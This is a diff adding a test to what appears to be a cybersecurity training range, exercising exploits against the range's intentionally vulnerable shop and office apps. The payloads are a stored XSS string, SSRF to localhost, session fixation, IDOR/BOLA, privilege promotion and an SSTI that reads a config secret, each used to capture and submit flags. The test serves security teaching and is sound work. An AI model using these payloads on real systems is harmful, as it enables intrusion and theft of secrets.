@@ -1726,6 +1726,114 @@ def test_books_splunk_siem_and_proctored_practical_exams(pclient):
     assert json_mod  # keep import used cleanly
 
 
+def test_cartkart_ecommerce_and_nexuscorp_office_targets(pclient):
+    c, app_mod = pclient
+    assert login_student(c, app_mod=app_mod).status_code == 302
+
+    # 1. Range Targets Hub & Red Team Book display CartKart + NexusCorp modules
+    r_targets = c.get("/targets")
+    assert r_targets.status_code == 200
+    assert b"CartKart Online Shopping Store" in r_targets.data
+    assert b"NexusCorp Workplace Portal" in r_targets.data
+    r_rt_book = c.get("/books/red-team")
+    assert r_rt_book.status_code == 200 and b"NexusCorp: Pre-Auth SSO Session Fixation" in r_rt_book.data
+
+    # Verify zero inline scripts on portal entry pages
+    for path in ("/shop/", "/corp/", "/corp/login", "/corp/directory", "/corp/it-desk"):
+        resp = c.get(path)
+        assert resp.status_code == 200
+        assert not re.search(rb"<script(?![^>]*\bsrc=)", resp.data, re.I)
+
+    captured_flags = {}
+
+    # 2. CartKart E-Commerce Exploits
+    # 2a. Checkout price tampering
+    r_ck_tamper = c.post(
+        "/shop/checkout",
+        data={"product_id": "quantum-workstation", "qty": "1", "unit_price": "1"},
+    )
+    assert r_ck_tamper.status_code == 200
+    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_ck_tamper.data.decode("utf-8"))
+    assert m
+    captured_flags["shop_price_tamper"] = m.group(1)
+
+    # 2b. GST Invoice IDOR (#1001)
+    r_ck_idor = c.get("/shop/orders/1001")
+    assert r_ck_idor.status_code == 200
+    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_ck_idor.data.decode("utf-8"))
+    assert m
+    captured_flags["shop_order_idor"] = m.group(1)
+
+    # 2c. Stored XSS in Product Reviews (CSP + WAF sandbox safe)
+    r_ck_xss = c.post(
+        "/shop/product/quantum-workstation/review",
+        data={"author": "hacker", "comment": "<img src=x onerror=alert(1)>"},
+        follow_redirects=True,
+    )
+    assert r_ck_xss.status_code == 200
+    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_ck_xss.data.decode("utf-8"))
+    assert m
+    captured_flags["shop_stored_xss"] = m.group(1)
+
+    # 2d. Seller Webhook SSRF -> warehouse metadata
+    r_ck_ssrf = c.post(
+        "/shop/seller/sync",
+        data={"feed_url": "http://127.0.0.1/shop/internal/warehouse-secrets"},
+    )
+    assert r_ck_ssrf.status_code == 200
+    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_ck_ssrf.data.decode("utf-8"))
+    assert m
+    captured_flags["shop_webhook_ssrf"] = m.group(1)
+
+    # 3. NexusCorp Office & API Exploits
+    # 3a. Session Fixation via ?sid=
+    c.get("/corp/login?sid=FIXED_SID_999")
+    r_sso = c.post(
+        "/corp/login?sid=FIXED_SID_999",
+        data={"username": "kiran.patel", "password": "Nexus@2026"},
+    )
+    assert r_sso.status_code == 200
+    assert "corp_sid=FIXED_SID_999" in " ".join(r_sso.headers.getlist("Set-Cookie"))
+    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_sso.data.decode("utf-8"))
+    assert m
+    captured_flags["corp_session_fixation"] = m.group(1)
+
+    # 3b. OWASP API1 BOLA + Excessive Data Exposure
+    r_bola = c.get("/corp/api/v1/employees/1?include=secrets")
+    assert r_bola.status_code == 200
+    captured_flags["corp_api_bola"] = r_bola.get_json()["flag"]
+
+    # 3c. OWASP API5 Broken Function-Level Auth
+    r_bfla = c.post("/corp/api/v1/admin/promote", json={"username": "kiran.patel", "role": "it_admin"})
+    assert r_bfla.status_code == 200
+    captured_flags["corp_api_bfla"] = r_bfla.get_json()["flag"]
+
+    # 3d. HR Memo SSTI (`{{7*7}}` probe then `{{config.VAULT_SECRET}}`)
+    r_ssti_probe = c.post("/corp/it-desk/memo-preview", data={"memo": "Check {{7*7}}"})
+    assert r_ssti_probe.status_code == 200 and b"Check 49" in r_ssti_probe.data
+    r_ssti = c.post("/corp/it-desk/memo-preview", data={"memo": "{{config.VAULT_SECRET}}"})
+    m = re.search(r"(FLAG\{bam_[^\}]+\})", r_ssti.data.decode("utf-8"))
+    assert m
+    captured_flags["corp_ssti_memo"] = m.group(1)
+
+    # 4. Submit all 8 flags via /range/<slug>/submit (also checking wrong-flag rejection)
+    assert len(captured_flags) == 8
+    r_wrong = c.post(
+        "/range/shop_price_tamper/submit",
+        data={"csrf_token": extract_csrf(c.get("/range/shop_price_tamper").data), "flag": "FLAG{wrong}"},
+        follow_redirects=True,
+    )
+    assert b"Incorrect flag" in r_wrong.data
+
+    for slug, flag_val in captured_flags.items():
+        tok = extract_csrf(c.get(f"/range/{slug}").data)
+        r_ok = c.post(f"/range/{slug}/submit", data={"csrf_token": tok, "flag": flag_val}, follow_redirects=True)
+        assert r_ok.status_code == 200 and b"Target Flag Verified" in r_ok.data
+
+    assert b"8 / 8" in c.get("/targets").data
+
+
+
 
 
 
